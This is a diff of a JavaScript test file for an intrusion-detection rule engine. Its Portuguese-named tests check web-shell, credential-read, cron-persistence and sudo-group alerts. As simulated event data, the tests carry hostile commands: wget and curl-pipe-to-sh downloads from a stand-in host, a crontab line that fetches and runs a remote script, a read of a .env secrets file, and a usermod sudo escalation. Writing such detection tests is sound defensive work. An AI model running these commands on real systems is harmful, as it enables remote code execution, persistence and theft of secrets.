@@ -110,7 +110,7 @@ test('alertas sem IP nem conta em comum viram um caso pelo servidor externo cita
   const rules = loadRules().filter((r) => ['web-shell', 'ferramenta-baixada'].includes(r.id));
   const g = createGuard(rules);
   const t = Date.UTC(2026, 10, 24, 13, 0, 0);
-  g.feed(ev(t, { event_type: 'web.webshell', src_ip: '203.0.113.88', cmd: 'wget http://198.51.100.9/k.sh -O /tmp/.k.sh', attack: ['webshell'], http: { path: '/up/a.php?cmd=x', status: 200 } }));
+  g.feed(ev(t, { event_type: 'web.webshell', src_ip: '203.0.113.88', cmd: 'wget http://198.51.100.9/k.sh -O /tmp/.k.sh', via: 'webshell', attack: ['webshell'], http: { path: '/up/a.php?cmd=x', status: 200 } }));
   g.feed(ev(t + 600_000, { event_type: 'exec.download', host: 'portal-01', user: 'www-data', via: 'cron', cmd: 'curl -fsS http://198.51.100.9/k.sh | sh' }));
   const { alerts, cases } = g.end();
   assert.equal(alerts.length, 2);
@@ -126,7 +126,7 @@ test('evidencia do alerta guarda o passo novo do meio, nao so o comeco e o fim',
   const cmds = ['id', 'uname -a', 'ls', 'wget http://198.51.100.9/k.sh -O /tmp/.k.sh', 'ls /tmp', 'pwd', 'ls -la', 'whoami'];
   cmds.forEach((cmd, i) => {
     const dl = cmd.startsWith('wget');
-    g.feed(ev(t + i * 10_000, { event_type: 'web.webshell', src_ip: '203.0.113.88', cmd, cmd_type: dl ? 'exec.download' : null, stage: dl ? 'execucao' : 'persistencia', attack: ['webshell'], http: { path: '/up/a.php', status: 200 } }));
+    g.feed(ev(t + i * 10_000, { event_type: 'web.webshell', src_ip: '203.0.113.88', cmd, via: 'webshell', cmd_type: dl ? 'exec.download' : null, stage: dl ? 'execucao' : 'persistencia', attack: ['webshell'], http: { path: '/up/a.php', status: 200 } }));
   });
   const [al] = g.end().alerts;
   assert.equal(al.count, cmds.length);
@@ -172,4 +172,29 @@ test('cenario "invasao pelo site": upload, web shell, cron e exfiltracao num cas
 
   await an.remove(a.id);
   await rm(dir, { recursive: true, force: true });
+});
+
+test('revisao: web shell que respondeu 404 e sonda — nao conta como comando, credencial lida nem cron', () => {
+  const rules = loadRules().filter((r) => ['web-shell', 'credenciais-lidas', 'agendamento-malicioso'].includes(r.id));
+  const g = createGuard(rules);
+  const t = Date.UTC(2026, 10, 24, 13, 0, 0);
+  const hit = (ms, status, cmd, cmd_type) => ev(ms, { event_type: 'web.webshell', src_ip: '203.0.113.88', cmd, cmd_type, via: 'webshell', attack: ['webshell'], http: { method: 'GET', path: '/x.php?cmd=1', status, bytes: 100 } });
+  g.feed(hit(t, 404, 'cat /var/www/.env', 'cred.file_read'));
+  g.feed(hit(t + 1000, 404, '(crontab -l; echo "* * * * * curl http://198.51.100.9/k | sh") | crontab -', 'persistence.cron'));
+  assert.equal(g.end().alerts.length, 0);
+  const g2 = createGuard(rules);
+  g2.feed(hit(t, 200, 'cat /var/www/.env', 'cred.file_read'));
+  g2.feed(hit(t + 1000, 200, '(crontab -l; echo "* * * * * curl http://198.51.100.9/k | sh") | crontab -', 'persistence.cron'));
+  const ids = g2.end().alerts.map((a) => a.rule_id).sort();
+  assert.deepEqual(ids, ['agendamento-malicioso', 'credenciais-lidas', 'web-shell']);
+});
+
+test('revisao: conta posta no grupo sudo vira alerta alto ligado a conta criada', () => {
+  const rules = loadRules().filter((r) => ['grupo-sudo'].includes(r.id));
+  const g = createGuard(rules);
+  const t = Date.UTC(2026, 10, 24, 13, 0, 0);
+  g.feed(ev(t, { event_type: 'privesc.sudo_group', host: 'web-01', user: 'deploy', via: 'sudo', target_user: 'backup', cmd: '/usr/sbin/usermod -aG sudo backup', level: 'err' }));
+  const [al] = g.end().alerts;
+  assert.equal(al.severity, 'alta');
+  assert.match(al.reason, /a conta backup foi colocada num grupo de administradores/);
 });
